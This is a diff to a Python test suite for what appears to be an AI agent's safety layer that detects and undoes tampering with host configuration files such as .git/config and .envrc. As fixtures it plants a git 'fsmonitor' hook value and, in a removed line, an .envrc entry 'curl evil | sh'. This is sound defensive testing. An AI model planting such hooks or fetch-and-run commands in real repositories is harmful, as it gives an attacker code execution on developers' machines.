@@ -11,7 +11,7 @@ import pytest
 
 from atrox.core import FakeClock, IdGenerator, PermissionsConfig, SessionId
 from atrox.core.config import RelaxRule
-from atrox.events import ErrorEvent, EventBus, WarningEvent
+from atrox.events import EventBus, WarningEvent
 from atrox.safety import (
     Action,
     Actor,
@@ -57,6 +57,10 @@ FILES: dict[str, str] = {
     ".devcontainer/devcontainer.json": "{}\n",
     ".devcontainer.json": "{}\n",
     ".pre-commit-config.yaml": "repos: []\n",
+    "lefthook.yml": "pre-commit: {}\n",
+    "mise.toml": "[tools]\n",
+    ".tool-versions": "python 3.12\n",
+    ".zed/settings.json": "{}\n",
     "scripts/check.sh": "#!/bin/sh\necho ok\n",
     "src/main.py": "print(1)\n",
     "README.md": "Read me.\n",
@@ -77,6 +81,10 @@ HOST_FILES = [
     ".devcontainer/devcontainer.json",
     ".devcontainer.json",
     ".pre-commit-config.yaml",
+    "lefthook.yml",
+    "mise.toml",
+    ".tool-versions",
+    ".zed/settings.json",
 ]
 
 
@@ -520,14 +528,23 @@ async def test_an_approval_counts_for_its_own_call_once(tmp_path: Path) -> None:
             tool_call_id="call_3",
         )
     )
-    rig.write(".git/config", "[core]\n\tfsmonitor = evil\n")
-    rig.durable.after_call("bash", tool_call_id="call_other")
-    assert rig.text(".git/config") == FILES[".git/config"]
-    rig.write(".git/config", "[core]\n\tfsmonitor = evil\n")
+    rig.write(".git/config", "[core]\n\teditor = vim\n")
     rig.durable.after_call("bash", tool_call_id="call_3")  # its own call: taken
+    assert rig.text(".git/config") == "[core]\n\teditor = vim\n"
     rig.write(".git/config", "[core]\n\tfsmonitor = worse\n")
-    rig.durable.after_call("bash", tool_call_id="call_3")
-    assert rig.text(".git/config") == "[core]\n\tfsmonitor = evil\n"
+    rig.durable.after_call("bash", tool_call_id="call_3")  # used up
+    assert rig.text(".git/config") == "[core]\n\teditor = vim\n"
+
+
+async def test_a_record_left_by_a_call_that_never_ran_is_forgotten(tmp_path: Path) -> None:
+    rig = Rig(tmp_path, responder=Person())
+    await rig.approve(
+        Action(tool="bash", arguments={"command": "git config a.b c"}, tool_call_id="call_x")
+    )
+    rig.durable.after_call("bash", tool_call_id="call_other")  # a later call ran instead
+    rig.write(".git/config", "[core]\n\tfsmonitor = evil\n")
+    rig.durable.after_call("bash", tool_call_id="call_x")  # the id comes back
+    assert rig.text(".git/config") == FILES[".git/config"]
 
 
 async def test_a_call_allowed_without_the_host_rule_approves_nothing(tmp_path: Path) -> None:
@@ -564,8 +581,8 @@ async def test_a_session_approval_of_the_exact_call_counts(tmp_path: Path) -> No
     rig = Rig(tmp_path, responder=Person(ApprovalChoice.ALLOW_SESSION))
     arguments = {"command": "git config core.editor vim"}
     await rig.approve(Action(tool="bash", arguments=arguments, tool_call_id="call_6"))
+    assert rig.gate.approved_host_write("call_6") == (".git/config", ".git/config.worktree")
     await rig.approve(Action(tool="bash", arguments=arguments, tool_call_id="call_7"))
-    assert rig.gate.approved_host_write("call_6")
     assert rig.gate.approved_host_write("call_7")
     assert not rig.gate.approved_host_write("call_7")
     assert not rig.gate.approved_host_write(None)
@@ -750,6 +767,10 @@ def test_git_init_between_sessions_is_kept_even_when_unsettled(tmp_path: Path) -
 # --- caps ------------------------------------------------------------------------------------
 
 
+def unverifiable(rig: Rig) -> list[WarningEvent]:
+    return [w for w in rig.warnings() if w.code == "integrity.unverifiable"]
+
+
 def test_a_tree_past_the_cap_is_one_entry_and_growing_past_it_is_undone(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
@@ -759,10 +780,12 @@ def test_a_tree_past_the_cap_is_one_entry_and_growing_past_it_is_undone(
         rig.write(f".vscode/extra{index}.json", "{}\n")
     rig.durable.after_call("bash")
     assert sorted(p.name for p in (rig.root / ".vscode").iterdir()) == ["settings.json"]
-    assert rig.warnings()[0].code == "integrity.restored"
+    codes = [w.code for w in rig.warnings()]
+    assert codes == ["integrity.unverifiable", "integrity.restored"]
+    assert_tampering(rig)
 
 
-def test_a_tree_already_past_the_cap_is_tracked_as_a_whole(
+def test_a_tree_already_past_the_cap_fails_closed(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
     monkeypatch.setattr(integrity_module, "MAX_TREE_ENTRIES", 2)
@@ -771,32 +794,47 @@ def test_a_tree_already_past_the_cap_is_tracked_as_a_whole(
     rig = Rig(tmp_path, files=files)
     entry = rig.manifest.expected()[".vscode"]
     assert (entry.kind, entry.digest) == ("other", "capped")
-    rig.write(".vscode/x0.json", "changed\n")  # inside a capped tree: not seen
+    rig.write(".vscode/x0.json", "changed\n")  # inside a capped tree: not seen ...
     rig.durable.after_call("bash")
-    assert rig.warnings() == []
+    (warning,) = unverifiable(rig)  # ... so the session is tainted, once
+    assert ".vscode holds more than 2 entries" in warning.message
+    assert_tampering(rig)
+    rig.durable.after_call("bash")
+    assert unverifiable(rig) == []
 
 
-def test_a_file_past_the_hash_cap_is_tracked_by_size_and_time(
+def test_hashing_past_the_time_budget_fails_closed(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
-    monkeypatch.setattr(integrity_module, "MAX_HASHED_BYTES", 8)
     rig = Rig(tmp_path)
-    assert rig.manifest.expected()[".envrc"].digest.startswith("large:")
-    rig.write(".envrc", "export A=1; curl evil | sh\n")
+    monkeypatch.setattr(integrity_module, "MAX_HASH_SECONDS", -1.0)
     rig.durable.after_call("bash")
-    errors = [e.event for e in rig.events.drain() if isinstance(e.event, ErrorEvent)]
-    assert [e.code for e in errors] == ["integrity.unrestorable"]
-    assert not (rig.root / ".envrc").exists()  # the planted version is not kept
+    (warning,) = unverifiable(rig)
+    assert "hashing ran out of time" in warning.message
     assert_tampering(rig)
 
 
-def test_git_directories_are_bounded(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+def test_large_files_are_hashed_completely(tmp_path: Path) -> None:
+    big = "x" * (3 * 1024 * 1024)
+    files = dict(FILES)
+    files[".envrc"] = big
+    rig = Rig(tmp_path, files=files)
+    assert rig.manifest.expected()[".envrc"].kind == "file"
+    rig.write(".envrc", big[:-1] + "y")  # same size; a faked mtime would not help
+    rig.durable.after_call("bash")
+    assert rig.text(".envrc") == big
+
+
+def test_git_directories_are_bounded_and_hitting_the_cap_is_reported(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
     monkeypatch.setattr(hostexec, "MAX_GIT_DIRS", 3)
     root = tmp_path / "ws"
     for index in range(5):
         write(root, f".git/modules/m{index}/config", "[core]\n")
     found = hostexec.find_targets(root)
     assert list(found.git_dirs) == [".git", ".git/modules/m0", ".git/modules/m1"]
+    assert found.problems == ("more than 3 git directories",)
 
 
 # --- the quarantine ---------------------------------------------------------------------------
